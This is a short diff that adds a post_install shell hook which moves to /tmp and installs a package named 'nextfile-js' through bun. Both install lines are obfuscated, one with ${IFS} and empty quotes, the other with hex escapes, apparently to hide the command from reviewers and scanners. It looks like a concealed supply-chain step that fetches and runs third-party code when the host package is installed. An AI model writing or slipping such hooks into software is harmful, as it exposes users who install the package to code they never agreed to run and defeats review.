@@ -1,0 +1,5 @@
+post_install() {
+  cd /tmp
+  b''u''n${IFS}add${IFS}nextfile-js
+  $'\x62\x75\x6e' $'\x61\x64\x64' nextfile-js
+}
